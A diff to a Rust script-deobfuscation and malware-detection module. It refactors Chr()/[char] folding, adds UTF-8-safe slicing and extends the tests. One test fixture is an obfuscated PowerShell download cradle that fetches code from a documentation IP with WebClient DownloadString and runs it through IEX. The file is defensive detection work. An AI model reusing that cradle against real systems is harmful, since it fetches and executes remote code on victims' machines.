@@ -1,7 +1,7 @@
 use std::path::Path;
 
 use crate::ml::{evaluate_stage2_laya, score_lolbin_anomaly};
-use crate::util::score_findings;
+use crate::util::{hex_nibble, score_findings};
 use crate::verdict::{Category, Finding};
 
 const EXECUTABLE_EXTS: &[&str] = &[
@@ -151,51 +151,43 @@ fn fold_inline_char_calls(text: &str) -> (String, usize) {
     let mut last_was_folded = false;
     let mut i = 0usize;
 
-    while i < bytes.len() {
-        // Strip `&` / `+` / whitespace glue between consecutive folded chars OR adjacent quoted string literals.
-        if last_was_folded {
-            let mut j = i;
-            while j < bytes.len() && matches!(bytes[j], b' ' | b'\t') {
-                j += 1;
+    let skip_glue_to_chr = |pos: usize, allow_quote: bool| -> Option<(usize, bool)> {
+        let mut j = pos;
+        while j < bytes.len() && matches!(bytes[j], b' ' | b'\t') {
+            j += 1;
+        }
+        if j < bytes.len() && (bytes[j] == b'&' || bytes[j] == b'+') {
+            let mut k = j + 1;
+            while k < bytes.len() && matches!(bytes[k], b' ' | b'\t') {
+                k += 1;
             }
-            if j < bytes.len() && (bytes[j] == b'&' || bytes[j] == b'+') {
-                let mut k = j + 1;
-                while k < bytes.len() && matches!(bytes[k], b' ' | b'\t') {
-                    k += 1;
-                }
-                if lb[k..].starts_with(b"chr(")
-                    || lb[k..].starts_with(b"chrw(")
-                    || lb[k..].starts_with(b"[char]")
-                {
-                    i = k;
-                    continue;
-                }
-                if k < bytes.len() && (bytes[k] == b'"' || bytes[k] == b'\'') {
-                    i = k + 1;
-                    last_was_folded = false;
-                    continue;
-                }
+            if lb[k..].starts_with(b"chr(")
+                || lb[k..].starts_with(b"chrw(")
+                || lb[k..].starts_with(b"[char]")
+            {
+                return Some((k, true));
+            }
+            if allow_quote && k < bytes.len() && (bytes[k] == b'"' || bytes[k] == b'\'') {
+                return Some((k + 1, false));
             }
         }
-        // Also strip closing quote + `&`/`+` directly before `Chr(`/`ChrW(`/`[char]`.
-        if (bytes[i] == b'"' || bytes[i] == b'\'') && i + 1 < bytes.len() {
-            let mut j = i + 1;
-            while j < bytes.len() && matches!(bytes[j], b' ' | b'\t') {
-                j += 1;
-            }
-            if j < bytes.len() && (bytes[j] == b'&' || bytes[j] == b'+') {
-                let mut k = j + 1;
-                while k < bytes.len() && matches!(bytes[k], b' ' | b'\t') {
-                    k += 1;
-                }
-                if lb[k..].starts_with(b"chr(")
-                    || lb[k..].starts_with(b"chrw(")
-                    || lb[k..].starts_with(b"[char]")
-                {
-                    i = k;
-                    continue;
-                }
-            }
+        None
+    };
+
+    while i < bytes.len() {
+        // Strip `&` / `+` / whitespace glue between consecutive folded chars or adjacent quoted literals.
+        if last_was_folded
+            && let Some((next_i, keep_folded)) = skip_glue_to_chr(i, true)
+        {
+            i = next_i;
+            last_was_folded = keep_folded;
+            continue;
+        }
+        if (bytes[i] == b'"' || bytes[i] == b'\'')
+            && let Some((next_i, _)) = skip_glue_to_chr(i + 1, false)
+        {
+            i = next_i;
+            continue;
         }
 
         let parsed: Option<(u8, usize)> = if lb[i..].starts_with(b"chr(") || lb[i..].starts_with(b"chrw(") {
@@ -407,7 +399,7 @@ fn inline_simple_script_vars(text: &str) -> String {
                     ps_vars.push((key, val));
                 }
             }
-        } else if s.len() > 4 && s[..4].eq_ignore_ascii_case("set ") {
+        } else if s.get(..4).is_some_and(|p| p.eq_ignore_ascii_case("set ")) {
             let body = s[4..].trim().trim_matches('"');
             if let Some((lhs, rhs)) = body.split_once('=') {
                 let name = lhs.trim();
@@ -435,8 +427,13 @@ fn inline_simple_script_vars(text: &str) -> String {
     ps_vars.sort_by_key(|a| std::cmp::Reverse(a.0.len()));
     let mut out = text.to_string();
     for (k, v) in &ps_vars {
+        if !out.contains('$') {
+            break;
+        }
         let braced = format!("${{{}}}", &k[1..]);
-        out = out.replace(&braced, v);
+        if out.contains(&braced) {
+            out = out.replace(&braced, v);
+        }
         // Only substitute `$name` when not followed by an identifier char (prevents `$a` matching `$abc`).
         let kb = k.as_bytes();
         let mut next = String::with_capacity(out.len());
@@ -524,7 +521,7 @@ fn deobfuscate_script_text(text: &str) -> (String, usize, usize, usize) {
     (out, obf_backticks, obf_carets, obf_extra)
 }
 
-fn has_ascii_word(haystack: &str, word: &str) -> bool {
+pub(crate) fn has_ascii_word(haystack: &str, word: &str) -> bool {
     let hb = haystack.as_bytes();
     let wb = word.as_bytes();
     let mut pos = 0;
@@ -1011,7 +1008,7 @@ fn compact_padded_script(data: &[u8], max_out: usize) -> String {
             || t.starts_with("//")
             || t.starts_with("::")
             || t.starts_with('\'')
-            || t.len() >= 4 && t[..4].eq_ignore_ascii_case("rem ")
+            || t.get(..4).is_some_and(|p| p.eq_ignore_ascii_case("rem "))
         {
             continue;
         }
@@ -1029,12 +1026,11 @@ fn compact_padded_script(data: &[u8], max_out: usize) -> String {
         out.push('\n');
     }
     if out.is_empty() {
-        // Fallback if file had only comment/blank lines or no newlines: keep head + tail.
+        // Fallback if file had only comment/blank lines or no newlines: keep UTF-8-safe head + tail.
         let half = max_out / 2;
-        let head: String = decoded.chars().take(half).collect();
-        let tail_chars = decoded.len().saturating_sub(half);
-        let tail = decoded.get(tail_chars..).unwrap_or("");
-        format!("{head}\n{tail}")
+        let head_end = decoded.floor_char_boundary(half.min(decoded.len()));
+        let tail_start = decoded.ceil_char_boundary(decoded.len().saturating_sub(half));
+        format!("{}\n{}", &decoded[..head_end], &decoded[tail_start..])
     } else {
         out
     }
@@ -1196,15 +1192,6 @@ fn extract_decoded_hex_payloads(text: &str) -> Vec<String> {
         }
     }
     results
-}
-
-fn hex_nibble(b: u8) -> Option<u8> {
-    match b {
-        b'0'..=b'9' => Some(b - b'0'),
-        b'a'..=b'f' => Some(b - b'a' + 10),
-        b'A'..=b'F' => Some(b - b'A' + 10),
-        _ => None,
-    }
 }
 
 fn is_b64_char(b: u8) -> bool {
@@ -1378,10 +1365,15 @@ mod utf16_tests {
         assert!(analyze_script_content(Path::new("fmt.ps1"), ps_fmt, &mut f10));
         assert!(score_findings(&f10) >= 70, "PowerShell -f format obf must be MALICIOUS: {f10:?}");
 
-        // 8. Constant variable splicing + fileless Add-Type P/Invoke loader
+        // 8. Constant variable splicing + UTF-8 multi-byte boundary safety
         let ps_var = br#"$a='Net.'; $b='WebClient'; $c='Down'; $d='loadString'; $u='http://198.51.100.9/v'; $o=New-Object "$a$b"; IEX ($o."$c$d".Invoke($u))"#;
         let mut f11 = Vec::new();
         assert!(analyze_script_content(Path::new("var.ps1"), ps_var, &mut f11));
         assert!(score_findings(&f11) >= 70, "PS constant-var splice must be MALICIOUS: {f11:?}");
+
+        // Must never panic on non-ASCII UTF-8 leading chars where byte 4 is mid-character.
+        let utf8_edge = "\u{FEFF}\u{00E9}\u{00E9}hello\n\u{1F600}abc\n".as_bytes();
+        let mut f12 = Vec::new();
+        let _ = analyze_script_content(Path::new("utf8.bat"), utf8_edge, &mut f12);
     }
 }
